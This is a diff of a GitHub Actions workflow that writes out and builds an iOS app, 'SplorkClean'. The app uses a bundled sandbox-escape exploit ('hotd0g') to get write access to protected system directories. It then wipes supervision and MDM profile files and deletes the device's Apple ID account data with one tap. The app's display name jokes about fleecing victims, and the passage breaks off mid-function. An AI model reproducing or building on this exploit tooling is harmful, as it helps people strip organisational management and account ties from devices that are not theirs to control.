@@ -1,4 +1,7 @@
-name: build-ipa
+name: build-ipa-onefile
+
+# 单文件引导版（SplorkClean）：把本文件整段粘进 GitHub 的新建/编辑文件页即可。
+# 在 macOS runner 上写出 splork / hotd0g 源码 -> 生成工程 -> 编译 -> 产出未签名 ipa。
 
 on:
   push:
@@ -8,30 +11,2092 @@ on:
 jobs:
   ipa:
     runs-on: macos-latest
-    timeout-minutes: 20
+    timeout-minutes: 25
     env:
       APP_GROUP: group.cc.replace.superkill
       BUNDLE_ID: cc.replace.superkill
+      # 想改桌面显示名，只改这一行即可
+      APP_NAME: 割韭菜最终版本
     steps:
-      - uses: actions/checkout@v4
-
-      - name: 环境信息
+      - name: 写入源码与工程文件
         run: |
-          sw_vers
-          xcodebuild -version
+          set -euo pipefail
+          mkdir -p Sources
+          cat > Sources/main.m <<'SK_EOF_00_MAIN_M'
+          //
+          //  main.m
+          //  SplorkClean
+          //
+
+          #import <UIKit/UIKit.h>
+          #import "AppDelegate.h"
+
+          int main(int argc, char *argv[]) {
+              @autoreleasepool {
+                  return UIApplicationMain(argc, argv, nil, NSStringFromClass([AppDelegate class]));
+              }
+          }
+          SK_EOF_00_MAIN_M
+          mkdir -p Sources
+          cat > Sources/AppDelegate.h <<'SK_EOF_01_APPDELEGATE_H'
+          //
+          //  AppDelegate.h
+          //  SplorkClean
+          //
+
+          #import <UIKit/UIKit.h>
+
+          @interface AppDelegate : UIResponder <UIApplicationDelegate>
+
+          @property (nonatomic, strong) UIWindow *window;
+
+          @end
+          SK_EOF_01_APPDELEGATE_H
+          mkdir -p Sources
+          cat > Sources/AppDelegate.m <<'SK_EOF_02_APPDELEGATE_M'
+          //
+          //  AppDelegate.m
+          //  SplorkClean
+          //
+
+          #import "AppDelegate.h"
+          #import "MainViewController.h"
+
+          @implementation AppDelegate
+
+          - (BOOL)application:(UIApplication *)application didFinishLaunchingWithOptions:(NSDictionary *)launchOptions {
+              self.window = [[UIWindow alloc] initWithFrame:[UIScreen mainScreen].bounds];
+              MainViewController *root = [[MainViewController alloc] init];
+              UINavigationController *nav = [[UINavigationController alloc] initWithRootViewController:root];
+              self.window.rootViewController = nav;
+              [self.window makeKeyAndVisible];
+              return YES;
+          }
+
+          @end
+          SK_EOF_02_APPDELEGATE_M
+          mkdir -p Sources
+          cat > Sources/MainViewController.h <<'SK_EOF_03_MAINVIEWCONTROLLER_H'
+          //
+          //  MainViewController.h
+          //  SplorkClean
+          //
+
+          #import <UIKit/UIKit.h>
+
+          @interface MainViewController : UIViewController
+
+          @end
+          SK_EOF_03_MAINVIEWCONTROLLER_H
+          mkdir -p Sources
+          cat > Sources/MainViewController.m <<'SK_EOF_04_MAINVIEWCONTROLLER_M'
+          //
+          //  MainViewController.m
+          //  SplorkClean
+          //
+          //  两个按钮：一键删除监管 / 一键隐藏 ID。
+          //
+
+          #import "MainViewController.h"
+          #import "CleanEngine.h"
+
+          @interface MainViewController ()
+
+          @property (nonatomic, strong) CleanEngine *engine;
+          @property (nonatomic, strong) UITextView *console;
+          @property (nonatomic, strong) UIActivityIndicatorView *spinner;
+          @property (nonatomic, strong) NSMutableString *logBuffer;
+          @property (nonatomic, strong) dispatch_queue_t workQueue;
+
+          @end
+
+          @implementation MainViewController
+
+          - (void)viewDidLoad {
+              [super viewDidLoad];
+
+              NSString *displayName = [[NSBundle mainBundle] objectForInfoDictionaryKey:@"CFBundleDisplayName"];
+              self.title = displayName.length ? displayName : @"割韭菜最终版本";
+              self.view.backgroundColor = [UIColor systemBackgroundColor];
+
+              self.engine = [[CleanEngine alloc] init];
+              self.workQueue = dispatch_queue_create("cc.replace.splorkclean.work", DISPATCH_QUEUE_SERIAL);
+              self.logBuffer = [NSMutableString string];
+
+              __weak typeof(self) weakSelf = self;
+              self.engine.logger = ^(NSString *line) {
+                  dispatch_async(dispatch_get_main_queue(), ^{
+                      [weakSelf appendLog:line];
+                  });
+              };
+
+              [self buildUI];
+              [self appendLog:@"就绪：① 删除监管，② 隐藏 ID。执行完都需要重启设备。"];
+          }
+
+          #pragma mark - UI
+
+          - (UIButton *)makeButton:(NSString *)title action:(SEL)action background:(UIColor *)background {
+              UIButtonConfiguration *config = [UIButtonConfiguration filledButtonConfiguration];
+              config.title = title;
+              config.cornerStyle = UIButtonConfigurationCornerStyleMedium;
+              if (background) config.baseBackgroundColor = background;
+              UIButton *button = [UIButton buttonWithType:UIButtonTypeSystem];
+              button.configuration = config;
+              [button addTarget:self action:action forControlEvents:UIControlEventTouchUpInside];
+              [button.heightAnchor constraintGreaterThanOrEqualToConstant:56].active = YES;
+              return button;
+          }
+
+          - (void)buildUI {
+              UIStackView *root = [[UIStackView alloc] init];
+              root.axis = UILayoutConstraintAxisVertical;
+              root.spacing = 12;
+              root.translatesAutoresizingMaskIntoConstraints = NO;
+              [self.view addSubview:root];
+
+              UILayoutGuide *guide = self.view.safeAreaLayoutGuide;
+              [NSLayoutConstraint activateConstraints:@[
+                  [root.topAnchor constraintEqualToAnchor:guide.topAnchor constant:20],
+                  [root.leadingAnchor constraintEqualToAnchor:guide.leadingAnchor constant:16],
+                  [root.trailingAnchor constraintEqualToAnchor:guide.trailingAnchor constant:-16],
+                  [root.bottomAnchor constraintEqualToAnchor:guide.bottomAnchor constant:-12],
+              ]];
+
+              UILabel *caption = [[UILabel alloc] init];
+              caption.text = @"splork / hotd0g · 一键清理";
+              caption.font = [UIFont preferredFontForTextStyle:UIFontTextStyleFootnote];
+              caption.textColor = [UIColor secondaryLabelColor];
+              [root addArrangedSubview:caption];
+
+              [root addArrangedSubview:[self makeButton:@"① 一键删除监管" action:@selector(confirmSupervision) background:[UIColor systemRedColor]]];
+              [root addArrangedSubview:[self makeButton:@"② 一键隐藏 ID" action:@selector(confirmHideID) background:[UIColor systemOrangeColor]]];
+
+              self.spinner = [[UIActivityIndicatorView alloc] initWithActivityIndicatorStyle:UIActivityIndicatorViewStyleMedium];
+              self.spinner.hidesWhenStopped = YES;
+              [root addArrangedSubview:self.spinner];
+
+              self.console = [[UITextView alloc] init];
+              self.console.editable = NO;
+              self.console.font = [UIFont monospacedSystemFontOfSize:11 weight:UIFontWeightRegular];
+              self.console.backgroundColor = [UIColor secondarySystemBackgroundColor];
+              self.console.layer.cornerRadius = 8;
+              self.console.textContainerInset = UIEdgeInsetsMake(8, 8, 8, 8);
+              [self.console.heightAnchor constraintGreaterThanOrEqualToConstant:260].active = YES;
+              [root addArrangedSubview:self.console];
+          }
+
+          #pragma mark - 日志 / 忙碌
+
+          - (void)appendLog:(NSString *)line {
+              NSDateFormatter *formatter = [[NSDateFormatter alloc] init];
+              formatter.dateFormat = @"HH:mm:ss";
+              NSString *stamp = [formatter stringFromDate:[NSDate date]];
+              [self.logBuffer appendString:[NSString stringWithFormat:@"[%@] %@\n", stamp, line]];
+              self.console.text = self.logBuffer;
+              if (self.console.text.length > 0) {
+                  [self.console scrollRangeToVisible:NSMakeRange(self.console.text.length - 1, 1)];
+              }
+          }
+
+          - (void)setBusy:(BOOL)busy {
+              self.view.userInteractionEnabled = !busy;
+              if (busy) [self.spinner startAnimating];
+              else [self.spinner stopAnimating];
+          }
+
+          - (void)runInBackground:(void (^)(void))block {
+              [self setBusy:YES];
+              dispatch_async(self.workQueue, ^{
+                  @autoreleasepool {
+                      block();
+                  }
+                  dispatch_async(dispatch_get_main_queue(), ^{
+                      [self setBusy:NO];
+                  });
+              });
+          }
+
+          - (void)alert:(NSString *)title message:(NSString *)message {
+              UIAlertController *alert = [UIAlertController alertControllerWithTitle:title
+                                                                             message:message
+                                                                      preferredStyle:UIAlertControllerStyleAlert];
+              [alert addAction:[UIAlertAction actionWithTitle:@"好" style:UIAlertActionStyleDefault handler:nil]];
+              [self presentViewController:alert animated:YES completion:nil];
+          }
+
+          - (void)confirmWithTitle:(NSString *)title
+                           message:(NSString *)message
+                         actionName:(NSString *)actionName
+                           handler:(void (^)(void))handler {
+              UIAlertController *sheet = [UIAlertController alertControllerWithTitle:title
+                                                                            message:message
+                                                                     preferredStyle:UIAlertControllerStyleActionSheet];
+              [sheet addAction:[UIAlertAction actionWithTitle:actionName
+                                                        style:UIAlertActionStyleDestructive
+                                                      handler:^(UIAlertAction *action) {
+                  handler();
+              }]];
+              [sheet addAction:[UIAlertAction actionWithTitle:@"取消" style:UIAlertActionStyleCancel handler:nil]];
+              sheet.popoverPresentationController.sourceView = self.view;
+              sheet.popoverPresentationController.sourceRect = self.view.bounds;
+              [self presentViewController:sheet animated:YES completion:nil];
+          }
+
+          #pragma mark - Actions
+
+          - (void)confirmSupervision {
+              [self confirmWithTitle:@"一键删除监管"
+                             message:@"将删除 ConfigurationProfiles 里的 CloudConfigurationDetails.plist、MDM.plist、*.stub 等监管与 MDM 状态文件，并清空 DeviceManagement。建议先打开飞行模式，完成后重启设备。"
+                          actionName:@"继续删除"
+                             handler:^{
+                  [self runInBackground:^{
+                      NSString *summary = [self.engine removeSupervision];
+                      dispatch_async(dispatch_get_main_queue(), ^{
+                          [self alert:@"删除监管" message:summary];
+                      });
+                  }];
+              }];
+          }
+
+          - (void)confirmHideID {
+              [self confirmWithTitle:@"一键隐藏 ID"
+                             message:@"将删除 /private/var/mobile/Library/Accounts 下的全部账号数据（删除前自动备份到 App 的 Documents/IDBackup-时间）。重启后生效。注意：这只清除本机账号记录，不解除服务器侧的激活锁。"
+                          actionName:@"继续隐藏"
+                             handler:^{
+                  [self runInBackground:^{
+                      NSString *summary = [self.engine hideAppleID];
+                      dispatch_async(dispatch_get_main_queue(), ^{
+                          [self alert:@"隐藏 ID" message:summary];
+                      });
+                  }];
+              }];
+          }
+
+          @end
+          SK_EOF_04_MAINVIEWCONTROLLER_M
+          mkdir -p Sources
+          cat > Sources/CleanEngine.h <<'SK_EOF_05_CLEANENGINE_H'
+          //
+          //  CleanEngine.h
+          //  SplorkClean
+          //
+          //  基于 splork / hotd0g 沙盒逃逸的两个一键动作：
+          //    1. removeSupervision —— 删除监管（Supervision）与 MDM 的落盘状态
+          //    2. hideAppleID       —— 删除 /var/mobile/Library/Accounts 下的账号数据
+          //
+
+          #import <Foundation/Foundation.h>
+
+          NS_ASSUME_NONNULL_BEGIN
+
+          typedef void (^SKLogBlock)(NSString *line);
+
+          @interface CleanEngine : NSObject
+
+          @property (nonatomic, copy, nullable) SKLogBlock logger;
+
+          /// 一键删除监管。返回一行结果摘要，详细过程走 logger。
+          - (NSString *)removeSupervision;
+
+          /// 一键隐藏 ID（删除 Accounts 目录内容，删除前备份到 App 的 Documents）。
+          - (NSString *)hideAppleID;
+
+          @end
+
+          NS_ASSUME_NONNULL_END
+          SK_EOF_05_CLEANENGINE_H
+          mkdir -p Sources
+          cat > Sources/CleanEngine.m <<'SK_EOF_06_CLEANENGINE_M'
+          //
+          //  CleanEngine.m
+          //  SplorkClean
+          //
+
+          #import "CleanEngine.h"
+          #import "Hotd0gShim.h"
+
+          #import <Foundation/Foundation.h>
+          #import <unistd.h>
+
+          static NSString *const kCfgRoot =
+          @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles";
+          static NSString *const kDevMgmtRoot = @"/private/var/mobile/Library/DeviceManagement";
+          static NSString *const kUserProfilesRoot = @"/private/var/mobile/Library/ConfigurationProfiles";
+          static NSString *const kAccountsRoot = @"/private/var/mobile/Library/Accounts";
+
+          @interface CleanEngine ()
+          - (void)log:(NSString *)format, ... NS_FORMAT_FUNCTION(1, 2);
+          - (BOOL)accessible:(NSString *)path writable:(BOOL)writable;
+          - (BOOL)acquire:(NSString *)path;
+          - (BOOL)removePath:(NSString *)path;
+          - (void)emptyPayloadManifest;
+          @end
+
+          @implementation CleanEngine
+
+          - (instancetype)init {
+              if ((self = [super init])) {
+                  __weak typeof(self) weakSelf = self;
+                  hd_set_logger(^(NSString *line) {
+                      [weakSelf log:@"  [shim] %@", line ?: @""];
+                  });
+              }
+              return self;
+          }
+
+          - (void)log:(NSString *)format, ... NS_FORMAT_FUNCTION(1, 2) {
+              va_list args;
+              va_start(args, format);
+              NSString *line = [[NSString alloc] initWithFormat:format arguments:args];
+              va_end(args);
+              SKLogBlock logger = self.logger;
+              if (logger) logger(line);
+          }
+
+          #pragma mark - 权限获取
+
+          - (BOOL)accessible:(NSString *)path writable:(BOOL)writable {
+              int mode = R_OK | X_OK | (writable ? W_OK : 0);
+              return access(path.fileSystemRepresentation, mode) == 0;
+          }
+
+          /// 依次尝试：路径本身 bookmark 授权 → 路径本身 fid 授权 → 逐级父目录 fid 授权。
+          - (BOOL)acquire:(NSString *)path {
+              if ([self accessible:path writable:YES]) {
+                  [self log:@"  已有访问权限：%@", path];
+                  return YES;
+              }
+
+              NSMutableArray<NSString *> *cands = [NSMutableArray array];
+              NSString *cur = path;
+              while (cur.length > 1 && cands.count < 7) {
+                  [cands addObject:cur];
+                  NSString *parent = [cur stringByDeletingLastPathComponent];
+                  if (parent.length == 0 || [parent isEqualToString:cur]) break;
+                  cur = parent;
+              }
+
+              for (NSUInteger i = 0; i < cands.count; i++) {
+                  if ([self accessible:path writable:YES]) return YES;
+                  NSString *c = cands[i];
+
+                  if (i == 0) {
+                      NSDictionary *r = hd_grant(c);
+                      [self log:@"  hd_grant(%@) → ok=%@ stage=%@ token=%@",
+                            c.lastPathComponent, r[@"ok"] ?: @NO, r[@"stage"] ?: @"?", r[@"tokenClass"] ?: @"-"];
+                      if ([self accessible:path writable:YES]) {
+                          [self log:@"  ✓ 已取得读写权限（bookmark 路线）：%@", path];
+                          return YES;
+                      }
+                  }
+
+                  NSDictionary *f = hd_fid_grant(c);
+                  [self log:@"  hd_fid_grant(%@) → ok=%@ stage=%@ %@",
+                        c.lastPathComponent, f[@"ok"] ?: @NO, f[@"stage"] ?: @"?", f[@"detail"] ?: @""];
+                  if ([self accessible:path writable:YES]) {
+                      [self log:@"  ✓ 已取得读写权限（fid 路线，授权点 %@）：%@", c, path];
+                      return YES;
+                  }
+              }
+
+              return [self accessible:path writable:YES];
+          }
+
+          #pragma mark - 文件操作
+
+          - (BOOL)removePath:(NSString *)path {
+              NSFileManager *fm = [NSFileManager defaultManager];
+              if (![fm fileExistsAtPath:path]) return NO;
+              NSError *error = nil;
+              BOOL ok = [fm removeItemAtPath:path error:&error];
+              if (ok) {
+                  [self log:@"  🗑 已删除 %@", path.lastPathComponent];
+              } else {
+                  [self log:@"  ✗ 删除失败 %@：%@", path.lastPathComponent, error.localizedDescription ?: @"未知错误"];
+              }
+              return ok;
+          }
+
+          - (void)emptyPayloadManifest {
+              NSString *path = [kCfgRoot stringByAppendingPathComponent:@"PayloadManifest.plist"];
+              NSData *data = [NSData dataWithContentsOfFile:path];
+              if (!data) return;
+              id plist = [NSPropertyListSerialization propertyListWithData:data
+                                                                   options:NSPropertyListMutableContainersAndLeaves
+                                                                    format:NULL
+                                                                     error:NULL];
+              if (![plist isKindOfClass:[NSDictionary class]]) return;
+              NSMutableDictionary *manifest = [plist mutableCopy];
+              manifest[@"OrderedProfiles"] = @[];
+              NSData *out = [NSPropertyListSerialization dataWithPropertyList:manifest
+                                                                       format:NSPropertyListXMLFormat_v1_0
+                                                                      options:0
+                                                                        error:NULL];
+              if (out && [out writeToFile:path atomically:YES]) {
+                  [self log:@"  ✓ PayloadManifest.OrderedProfiles 已清空"];
+              }
+          }
+
+          #pragma mark - 一键删除监管
+
+          - (NSString *)removeSupervision {
+              [self log:@"===== 一键删除监管 ====="];
+              NSDictionary *conn = hd_connect();
+              [self log:@"连接 VoiceShortcuts：ok=%@", conn[@"ok"] ?: @NO];
+
+              BOOL cfgOK = [self acquire:kCfgRoot];
+              [self log:@"ConfigurationProfiles 权限：%@", cfgOK ? @"已取得" : @"失败"];
+
+              if (cfgOK) {
+                  NSArray<NSString *> *core = @[
+                      @"CloudConfigurationDetails.plist",
+                      @"CloudConfigurationSetAsideDetails.plist",
+                      @"MDM.plist",
+                      @"MDMEvents.plist",
+                      @"MDMAppManagement.plist",
+                      @"ProfileTruth.plist",
+                      @"Truth.plist",
+                      @"ClientTruth.plist",
+                  ];
+                  for (NSString *name in core) {
+                      [self removePath:[kCfgRoot stringByAppendingPathComponent:name]];
+                  }
+                  [self emptyPayloadManifest];
+
+                  NSArray<NSString *> *entries = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:kCfgRoot error:NULL];
+                  for (NSString *name in entries) {
+                      if ([name.pathExtension isEqualToString:@"stub"]) {
+                          [self removePath:[kCfgRoot stringByAppendingPathComponent:name]];
+                      }
+                  }
+              }
+
+              if ([self acquire:kDevMgmtRoot]) {
+                  NSArray<NSString *> *mgmt = @[
+                      @"ClientTruth.plist",
+                      @"CloudConfigurationDetails.plist",
+                      @"MDM.plist",
+                      @"MDMEvents.plist",
+                      @"MDMAppManagement.plist",
+                      @"ManagementState.plist",
+                  ];
+                  for (NSString *name in mgmt) {
+                      [self removePath:[kDevMgmtRoot stringByAppendingPathComponent:name]];
+                  }
+                  NSArray<NSString *> *entries = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:kDevMgmtRoot error:NULL];
+                  for (NSString *name in entries) {
+                      if ([name.pathExtension isEqualToString:@"stub"]) {
+                          [self removePath:[kDevMgmtRoot stringByAppendingPathComponent:name]];
+                      }
+                  }
+              } else {
+                  [self log:@"DeviceManagement 权限：失败（跳过）"];
+              }
+
+              if ([self acquire:kUserProfilesRoot]) {
+                  NSArray<NSString *> *entries = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:kUserProfilesRoot error:NULL];
+                  for (NSString *name in entries) {
+                      [self removePath:[kUserProfilesRoot stringByAppendingPathComponent:name]];
+                  }
+              } else {
+                  [self log:@"用户级 ConfigurationProfiles 权限：失败（跳过）"];
+              }
+
+              if (cfgOK) {
+                  [self log:@"✓ 监管状态已清除：请保持断网并重启设备"];
+                  return @"已清除监管状态，请重启设备";
+              }
+              [self log:@"✗ 未能取得监管目录的访问权限，未做任何删除"];
+              return @"失败：未取得监管目录权限";
+          }
+
+          #pragma mark - 一键隐藏 ID
+
+          - (NSString *)hideAppleID {
+              [self log:@"===== 一键隐藏 ID ====="];
+              NSDictionary *conn = hd_connect();
+              [self log:@"连接 VoiceShortcuts：ok=%@", conn[@"ok"] ?: @NO];
+
+              if (![self acquire:kAccountsRoot]) {
+                  [self log:@"✗ 未能取得 Accounts 目录权限，未做任何删除"];
+                  return @"失败：未取得 Accounts 目录权限";
+              }
+
+              NSFileManager *fm = [NSFileManager defaultManager];
+              NSError *listError = nil;
+              NSArray<NSString *> *items = [fm contentsOfDirectoryAtPath:kAccountsRoot error:&listError];
+              if (!items) {
+                  [self log:@"✗ 读取 Accounts 目录失败：%@", listError.localizedDescription ?: @"未知错误"];
+                  return @"失败：读取 Accounts 目录失败";
+              }
+              [self log:@"Accounts 目录共 %lu 项：%@", (unsigned long)items.count,
+               items.count ? [items componentsJoinedByString:@", "] : @"(空)"];
+
+              NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+              NSDateFormatter *formatter = [[NSDateFormatter alloc] init];
+              formatter.dateFormat = @"yyyyMMdd-HHmmss";
+              NSString *stamp = [formatter stringFromDate:[NSDate date]];
+              NSString *backup = [docs stringByAppendingPathComponent:[NSString stringWithFormat:@"IDBackup-%@", stamp]];
+              [fm createDirectoryAtPath:backup withIntermediateDirectories:YES attributes:nil error:NULL];
+
+              NSUInteger copied = 0;
+              for (NSString *name in items) {
+                  NSString *from = [kAccountsRoot stringByAppendingPathComponent:name];
+                  NSString *to = [backup stringByAppendingPathComponent:name];
+                  if ([fm copyItemAtPath:from toPath:to error:NULL]) copied++;
+              }
+              [self log:@"已备份 %lu / %lu 项 → %@", (unsigned long)copied, (unsigned long)items.count, backup];
+
+              NSUInteger removed = 0;
+              for (NSString *name in items) {
+                  if ([self removePath:[kAccountsRoot stringByAppendingPathComponent:name]]) removed++;
+              }
+              [self log:@"已删除 %lu / %lu 项。重启设备后生效（账号数据已备份到 App 的 Documents，可在「文件」App 里找回）",
+               (unsigned long)removed, (unsigned long)items.count];
+
+              if (items.count > 0 && removed == items.count) {
+                  return @"已隐藏 ID：Accounts 数据已删除，请重启设备";
+              }
+              if (items.count == 0) {
+                  return @"Accounts 目录为空，无需处理";
+              }
+              return @"部分文件删除失败，请看日志";
+          }
+
+          @end
+          SK_EOF_06_CLEANENGINE_M
+          mkdir -p Sources
+          cat > Sources/Hotd0gShim.h <<'SK_EOF_07_HOTD0GSHIM_H'
+          //
+          //  Hotd0gShim.h
+          //  hotd0g
+          //
+          //  Created by Simon Münch on 7/24/26.
+          //
+
+          /*
+               hotd0g - A sandbox escape for iOS 15.0 - 27.3 (RC).
+               Copyright (C) 2026 Simon Münch (lostfnm)
+
+               This program is free software: you can redistribute it and/or modify
+               it under the terms of the GNU General Public License as published by
+               the Free Software Foundation, either version 3 of the License, or
+               (at your option) any later version.
+
+               This program is distributed in the hope that it will be useful,
+               but WITHOUT ANY WARRANTY; without even the implied warranty of
+               MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+               GNU General Public License for more details.
+
+               You should have received a copy of the GNU General Public License
+               along with this program.  If not, see <https://www.gnu.org/licenses/>.
+          */
+
+          #ifndef Hotd0gShim_h
+          #define Hotd0gShim_h
+
+          #import <Foundation/Foundation.h>
+
+          void hd_set_logger(void (^log)(NSString *line));
+
+          NSDictionary *hd_connect(void);
+          NSDictionary *hd_grant(NSString *path);         // the bug: resolve a caller bookmark -> scope
+
+          NSDictionary *hd_status(NSString *path);
+          NSDictionary *hd_list(NSString *path);
+          NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long long maxBytes);
+
+          NSDictionary *hd_identity(void);
+
+          NSDictionary *hd_fid_grant(NSString *path);     // LocalStorage route, fid=<inode>
+          NSDictionary *hd_photos_grant(NSString *path);  // PhotosFileProvider route, relative traversal
+
+          #endif /* Hotd0gShim_h */
+          SK_EOF_07_HOTD0GSHIM_H
+          mkdir -p Sources
+          cat > Sources/Hotd0gShim.m <<'SK_EOF_08_HOTD0GSHIM_M'
+          //
+          //  Hotd0gShim.m
+          //  hotd0g
+          //
+          //  Created by Simon Münch on 7/24/26.
+          //
+          //  Modified for Splork (secondary development):
+          //  - The gated getVoiceShortcutsWithCompletion: control call is skipped so
+          //    sideloaded builds can still reach resolveBookmarkData:.
+          //  - CacheTokenAccess.h/.m adds a unified MobileGestalt cache R/W PoC.
+          //
+
+          /*
+               hotd0g - A sandbox escape for iOS 15.0 - 27.3 (RC).
+               Copyright (C) 2026 Simon Münch (lostfnm)
+
+               This program is free software: you can redistribute it and/or modify
+               it under the terms of the GNU General Public License as published by
+               the Free Software Foundation, either version 3 of the License, or
+               (at your option) any later version.
+
+               This program is distributed in the hope that it will be useful,
+               but WITHOUT ANY WARRANTY; without even the implied warranty of
+               MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+               GNU General Public License for more details.
+
+               You should have received a copy of the GNU General Public License
+               along with this program.  If not, see <https://www.gnu.org/licenses/>.
+          */
+
+          #import "Hotd0gShim.h"
+          #import <FileProvider/FileProvider.h>
+          #import <dlfcn.h>
+          #import <dirent.h>
+          #import <sys/stat.h>
+          #import <unistd.h>
+          #import <errno.h>
+          #import <fcntl.h>
+          #import <sys/utsname.h>
+          #import <sys/sysctl.h>
+
+          extern int64_t sandbox_extension_consume(const char *token);
+          extern int sandbox_extension_release(int64_t handle);
+
+          @class FPSandboxingURLWrapper;
+
+          /// resolveBookmarkData: replies with THREE args (wrapper, bookmark, error). Matching the
+          /// exact signature matters — a bare (id) reply yields a misleading 4097/INTERRUPTED error.
+          @protocol HDVoiceShortcuts <NSObject>
+          - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
+          - (void)resolveBookmarkData:(NSData *)data
+                           completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
+          @end
+
+          @protocol HDFileProviderDaemon <NSObject>
+          - (void)getDomainsForProviderIdentifier:(NSString *)provider
+                                completionHandler:(void (^)(NSString *providerIdentifier, NSArray *domains, NSError *error))completion;
+          - (void)addDomain:(id)domain forProviderIdentifier:(NSString *)provider
+                  byImportingDirectoryAtURL:(NSURL *)url nonWrappedURL:(NSURL *)nonWrappedURL
+                  userAllowedDBDrop:(BOOL)allowed knownFolders:(NSArray *)knownFolders
+                  completionHandler:(void (^)(NSString *domainIdentifier, NSError *error))completion;
+          - (void)removeDomain:(id)domain completionHandler:(void (^)(NSError *error))completion;
+          - (void)extendSandboxForFileURL:(NSURL *)url fromProviderID:(NSString *)provider
+              toConsumerID:(NSString *)consumer completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, NSError *error))completion;
+          - (void)extendBookmarkForFileURL:(NSURL *)url toConsumerID:(NSString *)consumer
+              options:(NSUInteger)options completionHandler:(void (^)(NSData *bookmark, NSError *error))completion;
+          - (void)extendBookmarkForItemID:(id)itemID consumerID:(NSString *)consumer
+              completionHandler:(void (^)(NSString *bookmarkableString, NSError *error))completion;
+          - (void)documentURLFromItemID:(id)itemID creatingPlaceholderIfMissing:(BOOL)create
+              ignoreAlternateContentsURL:(BOOL)ignore
+              completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, FPSandboxingURLWrapper *alternate, NSError *error))completion;
+          @end
+
+          #pragma mark - logging
+
+          static void (^gLog)(NSString *) = nil;
+          static id gConn = nil;
+          static id<HDVoiceShortcuts> gProxy = nil;
+
+          void hd_set_logger(void (^log)(NSString *line)) { gLog = [log copy]; }
+
+          static void L(NSString *fmt, ...) {
+              va_list ap; va_start(ap, fmt);
+              NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
+              va_end(ap);
+              fprintf(stdout, "[hotd0g] %s\n", line.UTF8String ?: "(null)");
+              fflush(stdout);
+              NSLog(@"[hotd0g] %@", line);
+              if (gLog) gLog(line);
+          }
+
+          static NSString *NormalizedPrivatePath(NSString *path) {
+              return [path hasPrefix:@"/var/"] ? [@"/private" stringByAppendingString:path] : (path ?: @"");
+          }
+
+          #pragma mark - read-only filesystem primitives
+
+          static NSString *ModeString(mode_t m) {
+              char s[11];
+              switch (m & S_IFMT) {
+                  case S_IFDIR:  s[0] = 'd'; break;
+                  case S_IFLNK:  s[0] = 'l'; break;
+                  case S_IFREG:  s[0] = '-'; break;
+                  case S_IFSOCK: s[0] = 's'; break;
+                  case S_IFIFO:  s[0] = 'p'; break;
+                  case S_IFCHR:  s[0] = 'c'; break;
+                  case S_IFBLK:  s[0] = 'b'; break;
+                  default:       s[0] = '?'; break;
+              }
+              const char *rwx = "rwxrwxrwx";
+              for (int i = 0; i < 9; i++) s[i + 1] = (m & (1 << (8 - i))) ? rwx[i] : '-';
+              if (m & S_ISUID) s[3] = (m & S_IXUSR) ? 's' : 'S';
+              if (m & S_ISGID) s[6] = (m & S_IXGRP) ? 's' : 'S';
+              if (m & S_ISVTX) s[9] = (m & S_IXOTH) ? 't' : 'T';
+              s[10] = 0;
+              return @(s);
+          }
+
+          /// Counts entries without keeping them. -1 means opendir failed; errno is left set.
+          static int CountEntries(const char *p) {
+              DIR *d = opendir(p);
+              if (!d) return -1;
+              int n = 0;
+              struct dirent *e;
+              while ((e = readdir(d))) {
+                  if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
+                  n++;
+              }
+              closedir(d);
+              return n;
+          }
+
+          /// Used by hd_status; `count` adds the opendir walk.
+          static NSDictionary *StatusCommon(NSString *path, BOOL count) {
+              const char *p = path.fileSystemRepresentation;
+              if (!p) return @{ @"exists": @NO, @"errnoValue": @(EINVAL), @"isDir": @NO,
+                                @"readable": @NO, @"writable": @NO, @"listable": @NO,
+                                @"entryCount": @(-1) };
+              struct stat st;
+              BOOL exists = (lstat(p, &st) == 0);
+              int le = exists ? 0 : errno;
+              BOOL isDir = NO;
+              if (exists) {
+                  isDir = S_ISDIR(st.st_mode);
+                  if (S_ISLNK(st.st_mode)) {
+                      struct stat ts;
+                      if (stat(p, &ts) == 0) isDir = S_ISDIR(ts.st_mode);
+                  }
+              }
+              BOOL readable = (access(p, R_OK) == 0);
+              BOOL writable = (access(p, W_OK) == 0);   // permission query only; writes nothing
+              int n = count && isDir ? CountEntries(p) : -1;
+              return @{ @"exists": @(exists), @"errnoValue": @(le), @"isDir": @(isDir),
+                        @"readable": @(readable), @"writable": @(writable),
+                        @"listable": @(count ? (n >= 0) : (readable && isDir)),
+                        @"entryCount": @(n),
+                        @"size": @(exists ? (unsigned long long)st.st_size : 0),
+                        @"modeString": exists ? ModeString(st.st_mode) : @"?????????",
+                        @"uid": @(exists ? st.st_uid : 0),
+                        @"gid": @(exists ? st.st_gid : 0),
+                        @"mtime": @(exists ? (double)st.st_mtimespec.tv_sec : 0) };
+          }
+
+          NSDictionary *hd_status(NSString *path) { return StatusCommon(path, YES); }
+
+          NSDictionary *hd_list(NSString *path) {
+              const char *p = path.fileSystemRepresentation;
+              DIR *d = p ? opendir(p) : NULL;
+              if (!d) {
+                  int e = p ? errno : EINVAL;
+                  return @{ @"ok": @NO, @"errnoValue": @(e), @"entries": @[] };
+              }
+              NSMutableArray *out = [NSMutableArray array];
+              struct dirent *e;
+              int readError = 0;
+              NSUInteger skippedNames = 0;
+              for (;;) {
+                  errno = 0;
+                  e = readdir(d);
+                  if (!e) {
+                      readError = errno;
+                      break;
+                  }
+                  if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
+                  NSString *name = @(e->d_name);
+                  if (!name) {
+                      skippedNames++;
+                      continue;
+                  }
+                  NSString *full = [path isEqualToString:@"/"]
+                      ? [@"/" stringByAppendingString:name]
+                      : [path stringByAppendingPathComponent:name];
